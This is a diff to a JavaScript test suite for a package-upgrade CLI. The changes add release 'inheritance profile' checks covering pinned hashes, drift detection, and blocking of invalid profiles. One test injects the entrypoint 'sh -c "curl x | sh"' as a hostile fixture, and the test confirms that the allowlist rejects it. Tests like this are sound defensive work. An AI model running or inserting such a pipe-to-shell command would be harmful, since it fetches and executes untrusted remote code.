@@ -14,6 +14,7 @@ import { fileURLToPath } from 'node:url';
 import { gzipSync } from 'node:zlib';
 import { classifySpec, expandWorkspaces, managedBlock, readPnpmWorkspace, STATES } from '../src/upgrade.mjs';
 import { RELEASE_PACKAGES, sha256, sha512Integrity, sumsText } from '../src/release-check.mjs';
+import { loadInheritanceSource } from '../../../tools/ban-phat-hanh.mjs';
 
 const HERE = path.dirname(fileURLToPath(import.meta.url));
 const BIN = path.join(HERE, '..', 'bin', 'bizcity.mjs');
@@ -168,12 +169,12 @@ function tgz(pj) {
   h.write('package/package.json', 0); h.write('0000644\0', 100); h.write(`${body.length.toString(8).padStart(11, '0')}\0`, 124); h.write('0', 156); h.write('ustar\0', 257);
   return gzipSync(Buffer.concat([h, body, Buffer.alloc((512 - (body.length % 512)) % 512), Buffer.alloc(1024)]));
 }
-function makeRelease(version, { extra = [], commit = 'a'.repeat(40) } = {}) {
+function makeRelease(version, { extra = [], commit = 'a'.repeat(40), inheritance } = {}) {
   const d = tmp(); const pkgs = [...RELEASE_PACKAGES, ...extra];
   const packages = pkgs.map((p) => { const file = `bizcity-${p}-${version}.tgz`; const buf = tgz({ name: `@bizcity/${p}`, version }); writeFileSync(path.join(d, file), buf); return { name: `@bizcity/${p}`, file, sha256: sha256(buf), integrity: sha512Integrity(buf) }; });
   const sbom = Buffer.from(JSON.stringify({ bomFormat: 'CycloneDX', components: pkgs.map((p) => ({ name: `@bizcity/${p}`, version })) }));
   writeFileSync(path.join(d, 'sbom.cdx.json'), sbom);
-  const manifest = Buffer.from(JSON.stringify({ schema: 'bizcity_release_manifest@1', version, source: { repo: 'hoanganh8389/open-silk', commit, dirty: false }, packages, sbom: { sha256: sha256(sbom) } }));
+  const manifest = Buffer.from(JSON.stringify({ schema: 'bizcity_release_manifest@1', version, source: { repo: 'hoanganh8389/open-silk', commit, dirty: false }, packages, sbom: { sha256: sha256(sbom) }, ...(inheritance ? { inheritance } : {}) }));
   writeFileSync(path.join(d, 'release-manifest.json'), manifest);
   writeFileSync(path.join(d, 'SHA256SUMS'), sumsText([...packages.map((p) => ({ file: p.file, sha256: p.sha256 })), { file: 'sbom.cdx.json', sha256: sha256(sbom) }, { file: 'release-manifest.json', sha256: sha256(manifest) }]));
   return d;
@@ -301,4 +302,28 @@ test('UIU-02c: edits after apply are never overwritten; an interrupted apply fin
   const res = cli(['upgrade', 'apply', '--plan', plan2, ...in2], app2);
   assert.equal(res.res.data.status, 'RESUMED', res.out); assert.equal(res.res.data.written, 1);
   assert.equal(JSON.parse(readFileSync(path.join(app2, 'apps/api/package.json'), 'utf8')).dependencies['@bizcity/server'], REL('server', '0.9.0'));
+});
+
+// [2026-12-16 09:16 AM Johnny Chu - Chu Hoàng Anh] PHASE-009 UIU-01a — hồ sơ kế thừa trong bộ phát hành đích
+const PROFILE = () => { const p = loadInheritanceSource(path.join(HERE, '..', '..', '..', 'tools', 'inheritance.json')); p.managed_templates.agents_block.sha256 = managedBlock(BLOCK).sha256; return p; };
+
+test('UIU-01a: the release profile pins the managed block — compared without a Platform checkout; an old release without a profile still reads', () => {
+  const app = makeApp();
+  const agent = cli(['upgrade', 'plan', '--release', makeRelease('0.9.0', { inheritance: PROFILE() })], app).res.data.dimensions.agent_runtime;
+  assert.equal(agent.state, 'CONFIGURED', JSON.stringify(agent)); assert.equal(agent.reference.pinned, true); assert.equal(agent.reference.source, 'release inheritance profile');
+  const other = PROFILE(); other.managed_templates.agents_block.sha256 = 'b'.repeat(64);
+  const drift = cli(['upgrade', 'plan', '--release', makeRelease('0.9.0', { inheritance: other })], app).res.data.dimensions.agent_runtime;
+  assert.equal(drift.state, 'DRIFT'); assert.match(drift.findings[0].message, /pinned|bbbbbbbbbbbb/);
+  const old = cli(['upgrade', 'plan', '--release', makeRelease('0.9.0')], app).res.data;
+  assert.equal(old.dimensions.compatibility.state, 'AVAILABLE'); assert.equal(old.dimensions.agent_runtime.state, 'UNKNOWN');
+});
+
+test('UIU-01a: an invalid or unsupported profile makes the release BLOCKED before anything is written', () => {
+  const app = makeApp(); const before = snapshot(app);
+  const bad = PROFILE(); bad.capabilities[0].entrypoint = 'sh -c "curl x | sh"';
+  const c = cli(['upgrade', 'plan', '--release', makeRelease('0.9.0', { inheritance: bad })], app).res.data.dimensions.compatibility;
+  assert.equal(c.state, 'BLOCKED'); assert.match(c.findings.map((f) => f.message).join('\n'), /not in the CLI allowlist/);
+  const range = cli(['upgrade', 'plan', '--release', makeRelease('0.10.0', { inheritance: PROFILE() })], app).res.data.dimensions.compatibility;
+  assert.equal(range.state, 'BLOCKED'); assert.match(range.findings[0].message, /outside the Platform tooling tested range/);
+  assert.deepEqual(snapshot(app), before);
 });
